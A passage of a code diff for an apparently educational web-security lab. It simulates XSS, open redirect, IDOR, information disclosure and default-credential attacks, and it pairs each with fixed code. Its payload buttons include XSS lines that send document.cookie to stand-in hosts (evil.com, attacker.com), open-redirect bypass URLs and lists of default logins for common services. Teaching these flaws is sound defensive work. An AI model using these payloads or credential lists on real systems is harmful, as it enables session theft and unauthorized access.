-        <div id="xss-r-output" style="background:#020304;border:1px solid var(--border);border-radius:3px;padding:14px;min-height:140px;font-family:var(--mono);font-size:11px;line-height:1.8;color:var(--text)">
-          <span style="color:var(--muted)">// Response will appear here...</span>
-        </div>
-      </div>
-    </div>
-    <div class="hint-box" style="margin-top:12px">
-      <strong>💡 Hint:</strong> Try the payloads above or craft your own. The server naively concatenates your input into the HTML response: <code>&lt;h2&gt;Results for: USER_INPUT&lt;/h2&gt;</code>. Event handlers like <code>onerror</code>, <code>onload</code>, and <code>onfocus</code> can bypass basic filters.
-    </div>`,
-  solution: `// Vulnerable code:
-echo "&lt;p&gt;Results for: " . $_GET['q'] . "&lt;/p&gt;";
-
-// Fix — always escape output:
-echo "&lt;p&gt;Results for: " . htmlspecialchars($_GET['q'], ENT_QUOTES, 'UTF-8') . "&lt;/p&gt;";
-
-// CSP header to prevent inline script execution:
-Content-Security-Policy: default-src 'self'; script-src 'nonce-RANDOM'`
+      <div class="hint"><strong>💡 Hint:</strong> The server does <code>echo "Results for: " . $input</code>. Try event handlers like <code>onerror</code>, <code>onload</code>, <code>onfocus</code>. The img/svg tags work even without script tags.</div>
+    `;
+    const chips = [
+      ["&lt;img src=x onerror=alert(1)&gt;", "<img src=x onerror=alert(1)>"],
+      ["&lt;svg onload=alert(1)&gt;","<svg onload=alert(1)>"],
+      ["&lt;script&gt;alert(1)&lt;/script&gt;","<script>alert(1)<\/script>"],
+      ["&lt;details open ontoggle=alert(1)&gt;","<details open ontoggle=alert(1)>"],
+      ["Cookie Steal","<img src=x onerror=\"fetch('//evil.com?c='+document.cookie)\">"]
+    ];
+    const cc = document.getElementById('xr-chips');
+    chips.forEach(([label, val]) => {
+      const b = document.createElement('button');
+      b.className = 'chip';
+      b.textContent = label.replace(/&lt;/g,'<').replace(/&gt;/g,'>').substring(0,22);
+      b.onclick = () => { document.getElementById('xr-inp').value = val; };
+      cc.appendChild(b);
+    });
+    document.getElementById('xr-exploit').onclick = () => {
+      const v = document.getElementById('xr-inp').value;
+      const out = document.getElementById('xr-out');
+      const hasPay = /<|on\w+=|javascript:/i.test(v);
+      if(hasPay){
+        out.innerHTML = `<span style="color:var(--muted);font-size:10px">HTTP/1.1 200 OK (vulnerable server)\n\nRendered HTML:</span>\n<span style="color:var(--red)">⚡ XSS PAYLOAD INJECTED!\n"Results for: ${H(v)}"\n\nIn a real browser this would execute.\nPayload not sanitized before innerHTML render.</span>`;
+        setTimeout(()=>{
+          const a=document.createElement('div');
+          a.style.cssText='margin-top:8px;background:#300;border:1px solid var(--red);padding:7px 11px;border-radius:3px;font-size:11px;color:var(--red)';
+          a.textContent='⚡ SIMULATED ALERT: '+(v.includes('cookie')?'session_id=abc123; auth=tok42':'XSS Executed!');
+          out.appendChild(a);
+        },300);
+      } else {
+        out.innerHTML = `<span style="color:var(--muted)">HTTP/1.1 200 OK\n\n</span><span style="color:var(--green)">Results for: ${H(v)}\n\n(No XSS payload detected)</span>`;
+      }
+    };
+    document.getElementById('xr-defend').onclick = () => {
+      const v = document.getElementById('xr-inp').value;
+      document.getElementById('xr-out').innerHTML = `<span style="color:var(--green)">HTTP/1.1 200 OK\n\nResults for: ${H(v)}\n\n✓ htmlspecialchars() applied.\nAll HTML chars escaped — payload neutralized!</span>`;
+    };
+  }
 },
 
+/* ── 02 OPEN REDIRECT ─────────────────────────────────── */
 'open-redirect': {
   title: 'Open Redirect',
-  cves: ['CVE-2023-35078','CVE-2022-36804','CVE-2021-40539'],
-  owasp: 'A01:2021 — Broken Access Control',
-  tags: ['auth'],
-  diff: 'easy',
-  desc: `<strong>Open Redirect</strong> vulnerabilities allow an attacker to redirect users to arbitrary external URLs via a trusted site. The server blindly redirects to whatever URL the <code>redirect</code> parameter contains. Used for phishing, OAuth token theft, and bypassing referrer checks. Commonly found in login and logout flows.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Redirect Parameter (?next=)</div>
-          <input type="text" id="redirect-input" value="/dashboard" placeholder="Enter redirect URL"/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('redirect-input','https://evil.com')">Direct External</div>
-          <div class="pchip" onclick="injectPayload('redirect-input','//evil.com')">Protocol-relative</div>
-          <div class="pchip" onclick="injectPayload('redirect-input','/\\evil.com')">Backslash bypass</div>
-          <div class="pchip" onclick="injectPayload('redirect-input','https://trusted.com.evil.com')">Subdomain trick</div>
-          <div class="pchip" onclick="injectPayload('redirect-input','javascript:alert(1)')">JS URI</div>
-        </div>
-        <button class="btn btn-exploit" onclick="openRedirect()" style="margin-top:12px">▶ SIMULATE REDIRECT</button>
-      </div>
-      <div class="terminal" id="redirect-out">
-<span class="prompt">$ </span><span class="muted-t">// Simulate GET /login?next=URL</span>
-      </div>
-    </div>
-    <div class="hint-box" style="margin-top:12px">
-      <strong>💡 Hint:</strong> The server does <code>header("Location: " . $_GET['next']);</code>. Try protocol-relative URLs (<code>//evil.com</code>) or backslash tricks to bypass naive host-checking filters.
-    </div>`,
-  solution: `// Vulnerable:
-header("Location: " . $_GET['next']);
+  diff: 'EASY', diffClass: 'easy',
+  cves: ['CVE-2023-35078','CVE-2022-36804'],
+  owasp: 'A01:2021 Broken Access Control',
+  desc: '<strong>Open Redirect</strong> lets attackers redirect users to arbitrary external URLs via a trusted site. The server blindly redirects to whatever URL the <code>?next=</code> parameter contains. Used for phishing and OAuth token theft. Commonly found in login/logout flows.',
+  sol: `// VULNERABLE:
+header("Location: " . $_GET['next']); // no validation!
 
-// Fix — allowlist approach:
+// FIXED — allowlist approach:
 $allowed = ['/dashboard', '/profile', '/home'];
-$next = $_GET['next'];
-if (in_array($next, $allowed)) {
-    header("Location: $next");
+if(in_array($_GET['next'], $allowed)){
+    header("Location: " . $_GET['next']);
 } else {
-    header("Location: /dashboard"); // default safe redirect
+    header("Location: /dashboard"); // safe default
 }
 
-// Or validate same-origin:
-$parsed = parse_url($next);
-if (!isset($parsed['host']) || $parsed['host'] === $_SERVER['HTTP_HOST']) {
-    header("Location: $next");
-}`
+// Or validate same-origin only:
+$parsed = parse_url($_GET['next']);
+if(!isset($parsed['host'])) header("Location: " . $_GET['next']);`,
+  render: function(el){
+    el.innerHTML = `
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Redirect Parameter (?next=)</label>
+            <input id="or-inp" type="text" value="/dashboard"/>
+          </div>
+          <div class="chips" id="or-chips"></div>
+          <div class="btn-row">
+            <button class="btn btn-red" id="or-exploit">▶ SIMULATE REDIRECT</button>
+          </div>
+        </div>
+        <div class="term" id="or-out"><span class="t-muted">// Redirect simulation appears here...</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> Try protocol-relative URLs (<code>//evil.com</code>), backslash tricks (<code>/\\evil.com</code>), or <code>javascript:</code> URIs to bypass host-only filters.</div>
+    `;
+    const chips = [
+      ['https://evil.com','https://evil.com'],
+      ['//evil.com (proto-relative)','//evil.com'],
+      ['/\\\\evil.com (backslash)','/\\evil.com'],
+      ['javascript:alert(1)','javascript:alert(1)'],
+      ['trusted.com.evil.com','https://trusted.com.evil.com'],
+    ];
+    const cc = document.getElementById('or-chips');
+    chips.forEach(([label,val])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=label;
+      b.onclick=()=>{ document.getElementById('or-inp').value=val; };
+      cc.appendChild(b);
+    });
+    document.getElementById('or-exploit').onclick = async () => {
+      const url = document.getElementById('or-inp').value;
+      const out = document.getElementById('or-out');
+      const isExternal = /^https?:\/\/(?!localhost|127|192\.168|10\.)/.test(url);
+      const isProtoRel = url.startsWith('//');
+      const isBackslash = url.includes('\\');
+      const isJS = url.startsWith('javascript:');
+      const threat = isExternal||isProtoRel||isBackslash||isJS;
+      out.innerHTML = `<span class="t-cyan">GET /login?next=${H(url)} HTTP/1.1\n</span>`;
+      await delay(400);
+      if(threat){
+        termAdd('or-out',`<span class="t-red">HTTP/1.1 302 Found\nLocation: ${H(url)}\n\n⚡ OPEN REDIRECT SUCCESSFUL!\nVictim browser follows redirect to:\n${H(url)}\n\nPhishing page loads — attacker steals credentials.\nReferrer/session tokens sent to attacker!</span>`);
+      } else {
+        termAdd('or-out',`<span class="t-green">HTTP/1.1 302 Found\nLocation: ${H(url)}\n\n✓ Safe internal redirect — no threat.</span>`);
+      }
+    };
+  }
 },
 
+/* ── 03 IDOR ──────────────────────────────────────────── */
 'idor': {
-  title: 'Insecure Direct Object Reference (IDOR)',
+  title: 'IDOR — Insecure Direct Object Reference',
+  diff: 'EASY', diffClass: 'easy',
   cves: ['CVE-2023-20887','CVE-2022-27925','CVE-2021-21985'],
-  owasp: 'A01:2021 — Broken Access Control',
-  tags: ['auth'],
-  diff: 'easy',
-  desc: `<strong>IDOR</strong> occurs when an application uses user-controllable input to access objects directly without proper authorization checks. By changing an ID in a request, an attacker can access other users' data. One of the most common and impactful vulnerabilities in modern web apps — frequently found in REST APIs.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Authenticated as User ID</div>
-          <input type="number" id="idor-myid" value="42" min="1" max="9999"/>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Requesting API: GET /api/users/{id}/profile</div>
-          <input type="number" id="idor-targetid" value="42" min="1" max="9999"/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="document.getElementById('idor-targetid').value='1'">Try ID=1 (admin?)</div>
-          <div class="pchip" onclick="document.getElementById('idor-targetid').value='41'">Try ID=41</div>
-          <div class="pchip" onclick="document.getElementById('idor-targetid').value='100'">Try ID=100</div>
-        </div>
-        <button class="btn btn-exploit" onclick="idorExploit()" style="margin-top:12px">▶ FETCH USER DATA</button>
-      </div>
-      <div class="terminal" id="idor-out">
-<span class="prompt">$ </span><span class="muted-t">// Send request to see if access control is enforced...</span>
-      </div>
-    </div>`,
-  solution: `// Vulnerable:
-$user_id = $_GET['id'];
-$data = db_query("SELECT * FROM users WHERE id = ?", [$user_id]);
-return json_encode($data); // No auth check!
+  owasp: 'A01:2021 Broken Access Control',
+  desc: '<strong>IDOR</strong> occurs when user-controllable input accesses objects without authorization checks. By changing an ID in a request, attackers access other users\' data. One of the most common and impactful vulnerabilities in REST APIs — frequently pays out in bug bounties.',
+  sol: `// VULNERABLE (no auth check):
+$data = db_query("SELECT * FROM users WHERE id = ?", [$_GET['id']]);
+return json_encode($data);
 
-// Fix — always verify ownership:
-$current_user = get_authenticated_user();
-$user_id = $_GET['id'];
-
-if ($current_user->id !== (int)$user_id && !$current_user->is_admin) {
+// FIXED — verify ownership:
+$me = get_authenticated_user();
+$id = (int)$_GET['id'];
+if($me->id !== $id && !$me->is_admin){
     http_response_code(403);
     return json_encode(['error' => 'Forbidden']);
 }
-$data = db_query("SELECT * FROM users WHERE id = ?", [$user_id]);`
+$data = db_query("SELECT * FROM users WHERE id = ?", [$id]);`,
+  render: function(el){
+    const fakeDB = {
+      1:  {id:1,username:'admin',email:'admin@corp.com',role:'ADMINISTRATOR',salary:'$250,000',api_key:'sk-admin-f8a2e9c1',ssn:'***-**-1234'},
+      41: {id:41,username:'bob',email:'bob@corp.com',role:'developer',salary:'$95,000'},
+      42: {id:42,username:'alice',email:'alice@corp.com',role:'user',salary:'$75,000'},
+      100:{id:100,username:'charlie',email:'charlie@corp.com',role:'hr',salary:'$85,000',hr_notes:'Performance issues Q2'},
+    };
+    el.innerHTML = `
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">You are logged in as User ID</label>
+            <input id="id-me" type="number" value="42" min="1"/>
+          </div>
+          <div class="fg">
+            <label class="fl">Requesting: GET /api/users/{id}/profile</label>
+            <input id="id-target" type="number" value="42" min="1"/>
+          </div>
+          <div class="chips" id="id-chips"></div>
+          <button class="btn btn-red" id="id-fetch" style="margin-top:8px">▶ FETCH USER DATA</button>
+        </div>
+        <div class="term" id="id-out"><span class="t-muted">// API response appears here...</span></div>
+      </div>
+    `;
+    [[1,'Try ID=1 (admin?)'],[41,'Try ID=41'],[100,'Try ID=100']].forEach(([v,l])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('id-target').value=v; };
+      document.getElementById('id-chips').appendChild(b);
+    });
+    document.getElementById('id-fetch').onclick = async () => {
+      const me = parseInt(document.getElementById('id-me').value)||42;
+      const tid = parseInt(document.getElementById('id-target').value)||42;
+      const out = document.getElementById('id-out');
+      out.innerHTML = `<span class="t-cyan">GET /api/users/${tid}/profile\nAuthorization: Bearer eyJhbGc...\n(Authenticated as user #${me})\n</span>`;
+      await delay(350);
+      const data = fakeDB[tid];
+      if(!data){
+        termAdd('id-out',`<span class="t-muted">HTTP/1.1 404 Not Found\n{"error":"User not found"}</span>`);
+        return;
+      }
+      if(tid===me){
+        termAdd('id-out',`<span class="t-green">HTTP/1.1 200 OK\n${JSON.stringify(data,null,2)}\n\n✓ Accessing your own data (authorized)</span>`);
+      } else {
+        const extra = tid===1?'\n⚡ ADMIN ACCOUNT EXPOSED — PRIVILEGE ESCALATION!':'\n⚡ UNAUTHORIZED DATA ACCESS!';
+        termAdd('id-out',`<span class="t-red">HTTP/1.1 200 OK  ← should be 403!\n${JSON.stringify(data,null,2)}${extra}\nNo ownership check was performed!</span>`);
+      }
+    };
+  }
 },
 
-'info-disclosure': {
+/* ── 04 INFO DISCLOSURE ───────────────────────────────── */
+'info-disc': {
   title: 'Information Disclosure',
+  diff: 'EASY', diffClass: 'easy',
   cves: ['CVE-2022-22965 (Spring4Shell)','CVE-2023-23397','CVE-2021-26855'],
-  owasp: 'A02:2021 — Cryptographic Failures',
-  tags: ['auth'],
-  diff: 'easy',
-  desc: `<strong>Information Disclosure</strong> occurs when an application unintentionally reveals sensitive data — stack traces, debug info, API keys, version numbers, internal paths, and user PII. Attackers fingerprint the application, find hidden endpoints, and discover secrets in HTTP headers, comments, and error messages.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-label" style="margin-bottom:8px">Probe Endpoints</div>
-        <div class="btn-row" style="flex-direction:column;gap:6px">
-          <button class="btn btn-exploit" onclick="infoDisclose('error')" style="text-align:left">GET /api/user?id=abc  (trigger error)</button>
-          <button class="btn btn-exploit" onclick="infoDisclose('debug')" style="text-align:left">GET /debug/phpinfo</button>
-          <button class="btn btn-exploit" onclick="infoDisclose('headers')" style="text-align:left">HEAD / (check headers)</button>
-          <button class="btn btn-exploit" onclick="infoDisclose('source')" style="text-align:left">GET /.git/config</button>
-          <button class="btn btn-exploit" onclick="infoDisclose('env')" style="text-align:left">GET /.env</button>
-          <button class="btn btn-exploit" onclick="infoDisclose('sitemap')" style="text-align:left">GET /sitemap.xml</button>
-        </div>
-      </div>
-      <div class="terminal" id="info-out">
-<span class="prompt">$ </span><span class="muted-t">// Click an endpoint to probe...</span>
-      </div>
-    </div>`,
-  solution: `// Disable debug in production:
-ini_set('display_errors', 0);
-error_reporting(0);
+  owasp: 'A02:2021 Cryptographic Failures',
+  desc: '<strong>Information Disclosure</strong> occurs when apps unintentionally reveal stack traces, debug info, API keys, version numbers, or credentials. Attackers fingerprint the stack, discover hidden endpoints, and harvest secrets from HTTP headers, comments, error messages, and exposed files.',
+  sol: `// Disable debug output in production:
+ini_set('display_errors', 0); error_reporting(0);
 
 // Generic error handler:
-set_exception_handler(function($e) {
-    error_log($e->getMessage()); // log internally
+set_exception_handler(function($e){
+    error_log($e->getMessage());
     http_response_code(500);
-    echo json_encode(['error' => 'Internal server error']);
+    echo json_encode(['error'=>'Internal server error']);
 });
 
-// Remove server headers:
+// Remove version headers:
 header_remove('X-Powered-By');
 header_remove('Server');
-// .htaccess — block sensitive files:
-// Deny access to .env, .git, composer.json, etc.`
+
+// Block sensitive files via .htaccess:
+// Deny .env, .git, composer.json, phpinfo.php`,
+  render: function(el){
+    const responses = {
+      error: {label:'GET /api/user?id=abc  (error)',color:'var(--red)',text:`HTTP/1.1 500 Internal Server Error\n\nFatal error: Uncaught mysqli_sql_exception\nQuery: SELECT * FROM users WHERE id=abc\nFile: /var/www/html/api/users.php line 47\n\nMySQL 8.0.32 / PHP 8.1.12\nServer: Apache/2.4.52 (Ubuntu)\n\n⚡ Stack trace exposes: DB queries, file paths, versions!`},
+      debug: {label:'GET /debug/phpinfo.php',color:'var(--red)',text:`HTTP/1.1 200 OK\n\nphpinfo() — PHP Version 8.1.12\nSystem: Linux webserver01 5.15.0 x86_64\n\n_ENV Variables:\nDB_HOST=db.internal.corp:3306\nDB_PASS=Sup3rS3cr3t!2024\nSECRET_KEY=a9f2e8c1d4b7\nAWS_SECRET=wJalrXUtnFEMI/K7MDENG...\n\n⚡ FULL CREDENTIAL DUMP via debug endpoint!`},
+      headers: {label:'HEAD /  (check headers)',color:'var(--orange)',text:`HTTP/1.1 200 OK\nServer: Apache/2.4.52 (Ubuntu)\nX-Powered-By: PHP/8.1.12\nX-Generator: WordPress 6.3.1\nX-Debug-Token: 3f9a2b\nVia: 1.1 internal-proxy-01.corp.com\n\n⚡ Attacker learns: OS, exact versions, proxy topology, debug tokens!`},
+      env: {label:'GET /.env',color:'var(--red)',text:`HTTP/1.1 200 OK\n\nDB_CONNECTION=mysql\nDB_PASSWORD=Pr0duct10n@2024!\nAWS_KEY=AKIAIOSFODNN7EXAMPLE\nAWS_SECRET=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\nSTRIPE_SECRET=sk_live_51H...\nJWT_SECRET=super_secret_key_2024\n\n⚡ FULL SECRET DUMP — all credentials exposed!`},
+      git: {label:'GET /.git/config',color:'var(--red)',text:`HTTP/1.1 200 OK\n\n[core]\n  repositoryformatversion = 0\n  filemode = true\n[remote "origin"]\n  url = https://github.com/corp/internal-webapp\n\n⚡ .git EXPOSED!\ngit-dumper https://target.com/.git ./output\nEntire source code can be reconstructed!`},
+      backup:{label:'GET /backup/db_2024.sql',color:'var(--red)',text:`HTTP/1.1 200 OK\nContent-Type: application/octet-stream\n\n-- MySQL dump 10.13\n-- Host: localhost\nCREATE TABLE users (\n  id int, username varchar(50),\n  password_hash varchar(255), ...\n);\nINSERT INTO users VALUES (1,'admin','$2y$10$abcdef...');\n\n⚡ ENTIRE DATABASE BACKUP EXPOSED publicly!`},
+    };
+    el.innerHTML = `
+      <div class="grid2" style="grid-template-columns:auto 1fr">
+        <div style="display:flex;flex-direction:column;gap:6px" id="id-btns"></div>
+        <div class="term" id="id-term"><span class="t-muted">// Click an endpoint to probe...</span></div>
+      </div>
+    `;
+    const bc = document.getElementById('id-btns');
+    Object.entries(responses).forEach(([k,r])=>{
+      const b=document.createElement('button');
+      b.className='btn btn-red';
+      b.style.fontSize='11px'; b.style.textAlign='left'; b.textContent=r.label;
+      b.onclick=()=>{ document.getElementById('id-term').innerHTML=`<span style="color:${r.color}">${H(r.text)}</span>`; };
+      bc.appendChild(b);
+    });
+  }
 },
 
-'default-creds': {
+/* ── 05 DEFAULT CREDENTIALS ───────────────────────────── */
+'def-creds': {
   title: 'Default Credentials',
+  diff: 'EASY', diffClass: 'easy',
   cves: ['CVE-2023-21839 (WebLogic)','CVE-2022-1388 (F5 BIG-IP)','CVE-2021-40539'],
-  owasp: 'A07:2021 — Identification and Authentication Failures',
-  tags: ['auth'],
-  diff: 'easy',
-  desc: `Devices and applications often ship with <strong>default credentials</strong>. Administrators frequently forget to change them. Attackers use published default credential lists to gain full access. This is responsible for massive IoT botnets and enterprise breaches. Tools like Shodan index thousands of devices with default logins.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Target Service</div>
-          <select id="cred-target">
-            <option value="router">Home Router (192.168.1.1)</option>
-            <option value="phpmyadmin">phpMyAdmin</option>
-            <option value="jenkins">Jenkins CI</option>
-            <option value="grafana">Grafana</option>
-            <option value="tomcat">Apache Tomcat</option>
-            <option value="mongo">MongoDB (no auth)</option>
-          </select>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Username</div>
-          <input type="text" id="cred-user" value="admin"/>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Password</div>
-          <input type="password" id="cred-pass" value="admin"/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="fillCreds('admin','admin')">admin:admin</div>
-          <div class="pchip" onclick="fillCreds('admin','password')">admin:password</div>
-          <div class="pchip" onclick="fillCreds('root','')">root:(empty)</div>
-          <div class="pchip" onclick="fillCreds('admin','1234')">admin:1234</div>
-          <div class="pchip" onclick="fillCreds('admin','admin123')">admin:admin123</div>
-        </div>
-        <button class="btn btn-exploit" onclick="tryDefaultCreds()" style="margin-top:12px">▶ ATTEMPT LOGIN</button>
-      </div>
-      <div class="terminal" id="cred-out">
-<span class="prompt">$ </span><span class="muted-t">// Try default credentials on target service...</span>
-      </div>
-    </div>`,
-  solution: `// Always change default creds at deployment.
-// Enforce strong password policy:
+  owasp: 'A07:2021 Identification & Authentication Failures',
+  desc: '<strong>Default credentials</strong> ship with routers, cameras, databases, and admin panels. Admins frequently forget to change them. Attackers use published lists and tools like Shodan to find exposed services. Responsible for massive IoT botnets and enterprise breaches worldwide.',
+  sol: `// Policy requirements:
+// - Force password change on first login
 // - Minimum 12 chars, mixed case, numbers, symbols
-// - Block common passwords with dictionary check
+// - Block common passwords via dictionary check
 // - Account lockout after N failed attempts
 
-// Rate limiting middleware:
+// Rate limiting (Express.js):
 app.use('/login', rateLimit({
-  windowMs: 15 * 60 * 1000,
-  max: 5, // 5 attempts per 15 min
-  message: 'Too many login attempts'
-}));`
+  windowMs: 15 * 60 * 1000, // 15 min window
+  max: 5,                    // 5 attempts max
+  message: 'Too many login attempts, try later'
+}));`,
+  render: function(el){
+    const db = {
+      router:     [['admin','admin'],['admin','password'],['root',''],['admin','1234']],
+      phpmyadmin: [['root',''],['root','root'],['admin','admin']],
+      jenkins:    [['admin','admin'],['jenkins','jenkins'],['admin','password']],
+      grafana:    [['admin','admin']],
+      tomcat:     [['tomcat','tomcat'],['admin','admin'],['tomcat','s3cret']],
+      mongo:      [['',''],['admin',''],['mongoadmin','']],
+    };
+    el.innerHTML = `
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Target Service</label>
+            <select id="dc-svc">
+              <option value="router">Home Router (192.168.1.1)</option>
+              <option value="phpmyadmin">phpMyAdmin</option>
+              <option value="jenkins">Jenkins CI</option>
+              <option value="grafana">Grafana</option>
+              <option value="tomcat">Apache Tomcat Manager</option>
+              <option value="mongo">MongoDB</option>
+            </select>
+          </div>
+          <div class="fg">
+            <label class="fl">Username</label>
+            <input id="dc-u" type="text" value="admin"/>
+          </div>
+          <div class="fg">
+            <label class="fl">Password</label>
+            <input id="dc-p" type="text" value="admin"/>
+          </div>
+          <div class="chips" id="dc-chips"></div>
+          <button class="btn btn-red" id="dc-btn" style="margin-top:8px">▶ ATTEMPT LOGIN</button>
+        </div>
+        <div class="term" id="dc-out"><span class="t-muted">// Login attempt output...</span></div>
+      </div>
+    `;
+    const presets = [['admin','admin'],['admin','password'],['root',''],['admin','1234'],['admin','admin123']];
+    presets.forEach(([u,p])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=u+':'+(p||'(empty)');
+      b.onclick=()=>{ document.getElementById('dc-u').value=u; document.getElementById('dc-p').value=p; };
+      document.getElementById('dc-chips').appendChild(b);
+    });
+    document.getElementById('dc-btn').onclick = async () => {
+      const svc = document.getElementById('dc-svc').value;
+      const u = document.getElementById('dc-u').value;
+      const p = document.getElementById('dc-p').value;
+      const out = document.getElementById('dc-out');
+      const valid = db[svc]||[];
+      const match = valid.find(([a,b])=>a===u&&b===p);
+      out.innerHTML=`<span class="t-cyan">POST /login HTTP/1.1\nHost: target-service\n\nusername=${H(u)}&password=${H(p)||'(empty)'}\n</span>`;
+      await delay(600);
+      if(match){
+        termAdd('dc-out',`<span class="t-red">HTTP/1.1 200 OK\n\n⚡ LOGIN SUCCESSFUL with DEFAULT CREDENTIALS!\nUser: ${H(u)} / Pass: ${H(p)||'(empty)'}\n\nFull admin access to ${svc.toUpperCase()} granted!\nAttacker has complete control of service.</span>`);
+      } else {
+        termAdd('dc-out',`<span class="t-green">HTTP/1.1 401 Unauthorized\n\n✗ Not a match for this service.\nKnown defaults: ${valid.map(([a,b])=>a+':'+(b||'(empty)')).join(', ')}\nTry the chips above!</span>`);
+      }
+    };
+  }
 },
 
+/* ── 06 STORED XSS ───────────────────────────────────── */
 'xss-stored': {
   title: 'Stored XSS',
+  diff: 'MED', diffClass: 'med',
   cves: ['CVE-2022-4956','CVE-2023-41030','CVE-2021-34429 (Jetty)'],
-  owasp: 'A03:2021 — Injection',
-  tags: ['injection'],
-  diff: 'medium',
-  desc: `<strong>Stored (Persistent) XSS</strong> is more dangerous than reflected XSS because the payload is saved to the database and executed every time any user views the affected page. Common vectors include comments, usernames, profile bios, and forum posts. Can lead to mass account takeover with a single injection.`,
-  lab: () => `
-    <div class="field-group">
-      <div class="field-label">Post a Comment (stored to DB)</div>
-      <input type="text" id="stored-name" placeholder="Your name" value="hacker"/>
-      <div style="margin-top:6px"></div>
-      <textarea id="stored-comment" placeholder="Comment content...">&lt;script&gt;document.cookie='stolen='+document.cookie; fetch('//attacker.com?c='+document.cookie)&lt;/script&gt;</textarea>
-    </div>
-    <div class="payload-chips">
-      <div class="pchip" onclick="document.getElementById('stored-comment').value='&lt;script&gt;alert(document.cookie)&lt;/script&gt;'">Cookie Alert</div>
-      <div class="pchip" onclick="document.getElementById('stored-comment').value='&lt;img src=x onerror=this.src=\\'//attacker.com?c=\\'+btoa(document.cookie)&gt;'">Base64 Exfil</div>
-      <div class="pchip" onclick="document.getElementById('stored-comment').value='&lt;a href=javascript:void(0) onmouseover=eval(atob(\\'YWxlcnQoMSk=\\'))&gt;hover me&lt;/a&gt;'">Obfuscated</div>
-      <div class="pchip" onclick="document.getElementById('stored-comment').value='&lt;svg/onload=fetch(`//attacker.com?data=${btoa(document.body.innerHTML)}`)&gt;'">HTML Dump</div>
-    </div>
-    <button class="btn btn-exploit" onclick="storedXSS(false)" style="margin-top:12px">▶ POST COMMENT</button>
-    <div style="margin-top:20px;border:1px solid var(--border);border-radius:3px;overflow:hidden">
-      <div style="padding:8px 12px;background:var(--surface);border-bottom:1px solid var(--border);font-family:var(--ui);font-size:11px;color:var(--muted);letter-spacing:1px">COMMENT SECTION (unsanitized render)</div>
-      <div id="stored-comments" style="padding:14px;min-height:80px;font-size:12px;line-height:1.8">
-        <div style="color:var(--muted);font-family:var(--ui)">No comments yet. Be the first!</div>
-      </div>
-    </div>
-    <div class="hint-box" style="margin-top:12px">
-      <strong>💡 Hint:</strong> The comment is saved and rendered with <code>innerHTML</code> — try injecting a payload that would fire for every visitor. Notice how stored XSS can self-replicate or keylog persistently.
-    </div>`,
-  solution: `// Vulnerable:
-db.save({ comment: req.body.comment }); // save raw
-res.send(comments.map(c => \`<p>\${c.comment}</p>\`)); // render raw
+  owasp: 'A03:2021 Injection',
+  desc: '<strong>Stored XSS</strong> is more dangerous than reflected — the payload is saved to the database and fires for every user who views the page. Common vectors: comments, usernames, profile bios. Can lead to mass account takeover with a single injection.',
+  sol: `// VULNERABLE:
+db.save({ comment: req.body.comment }); // raw!
+res.send('<p>' + comment + '</p>');     // raw render!
 
-// Fix — sanitize on input AND escape on output:
+// FIXED — sanitize on input AND escape on output:
 const DOMPurify = require('dompurify');
-const sanitized = DOMPurify.sanitize(req.body.comment, {ALLOWED_TAGS:[]});
-db.save({ comment: sanitized });
-// On render:
-res.send(comments.map(c => \`<p>\${he.encode(c.comment)}</p>\`));`
+const clean = DOMPurify.sanitize(req.body.comment, {ALLOWED_TAGS:[]});
+db.save({ comment: clean });
+
+// On render — always HTML-encode:
+res.send('<p>' + he.encode(comment) + '</p>');`,
+  render: function(el){
+    let storedComments = [];
+    el.innerHTML = `
+      <div class="fg">
+        <label class="fl">Name</label>
+        <input id="sx-name" type="text" value="hacker"/>
+      </div>
+      <div class="fg">
+        <label class="fl">Comment (stored, then rendered with innerHTML)</label>
+        <textarea id="sx-body"></textarea>
+      </div>
+      <div class="chips" id="sx-chips"></div>
+      <div class="btn-row">
+        <button class="btn btn-red" id="sx-post">▶ POST COMMENT</button>
+        <button class="btn btn-ghost" id="sx-clear">Clear All</button>
+      </div>
+      <div class="card" style="margin-top:14px">
+        <div class="chd" style="cursor:default"><div class="dot" style="background:var(--cyan)"></div>COMMENT SECTION (unsanitized innerHTML render)</div>
+        <div class="cbd" id="sx-list"><span style="color:var(--muted);font-family:var(--ui)">No comments yet.</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> The payload is saved and rendered with <code>innerHTML</code> — it fires for every user who views the page. Try a payload that would install a keylogger or silently steal cookies from all visitors.</div>
+    `;
+    const payloads = [
+      ['Cookie Alert','<script>alert(document.cookie)<\/script>'],
+      ['img onerror','<img src=x onerror=alert(document.cookie)>'],
+      ['Base64 Exfil','<img src=x onerror="this.src=\'//attacker.com?c=\'+btoa(document.cookie)">'],
+      ['SVG Onload','<svg onload=alert(document.domain)>'],
+      ['Link Hijack','<a href="javascript:alert(\'XSS\')">click me</a>'],
+    ];
+    payloads.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('sx-body').value=v; };
+      document.getElementById('sx-chips').appendChild(b);
+    });
+    const renderComments = () => {
+      const list = document.getElementById('sx-list');
+      if(!storedComments.length){ list.innerHTML='<span style="color:var(--muted);font-family:var(--ui)">No comments yet.</span>'; return; }
+      list.innerHTML='';
+      storedComments.forEach(c=>{
+        const d=document.createElement('div');
